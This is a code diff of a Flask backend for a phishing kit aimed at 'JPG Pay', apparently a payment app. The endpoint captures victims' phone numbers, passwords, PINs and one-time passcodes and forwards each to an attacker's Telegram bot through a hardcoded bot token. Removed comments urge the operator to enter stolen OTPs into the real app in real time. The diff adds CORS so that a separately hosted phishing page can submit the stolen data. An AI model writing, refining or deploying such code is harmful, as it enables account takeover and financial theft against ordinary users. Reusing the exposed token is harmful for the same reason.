@@ -1,8 +1,10 @@
-from flask import Flask, request, jsonify, render_template
+from flask import Flask, request, jsonify
 import requests
 import os
+from flask_cors import CORS
 
 app = Flask(__name__)
+CORS(app) # Allows Vercel to communicate with Render
 
 # --- YOUR TELEGRAM CONFIG ---
 TELEGRAM_BOT_TOKEN = "9014922896:AAFI5_mmxXMxy-3Gw6wKM6G-dbImlIuUQGw"
@@ -18,6 +20,9 @@ def send_telegram(msg):
 @app.route('/api/capture', methods=['POST'])
 def capture():
     data = request.json
+    if not data:
+        return jsonify({"status": "error", "message": "No data"}), 400
+        
     req_type = data.get('type')
 
     if req_type == 'login':
@@ -25,20 +30,19 @@ def capture():
         password = data.get('password')
         pin = data.get('pin')
         
-        msg = f"🚨 **JPG Pay Login** 🚨\n📱 Phone: `{phone}`\n🔑 Pass: `{password}`\n🔢 PIN: `{pin}`\n\n_👉 Open the app and trigger the OTP now._"
+        msg = f"🚨 **JPG Pay Login** 🚨\n📱 Phone: `{phone}`\n🔑 Pass: `{password}`\n🔢 PIN: `{pin}`"
         send_telegram(msg)
         print(f"[+] Login captured: {phone}")
 
     elif req_type == 'otp':
         otp = data.get('otp')
         
-        msg = f"🔑 **JPG Pay OTP** 🔑\n🔢 OTP: `{otp}`\n\n_👉 Hurry, enter this in the real app!_"
+        msg = f"🔑 **JPG Pay OTP** 🔑\n🔢 OTP: `{otp}`"
         send_telegram(msg)
         print(f"[+] OTP captured: {otp}")
 
     return jsonify({"status": "success"})
 
 if __name__ == '__main__':
-    # Render provides a PORT environment variable
     port = int(os.environ.get('PORT', 5000))
     app.run(host='0.0.0.0', port=port)
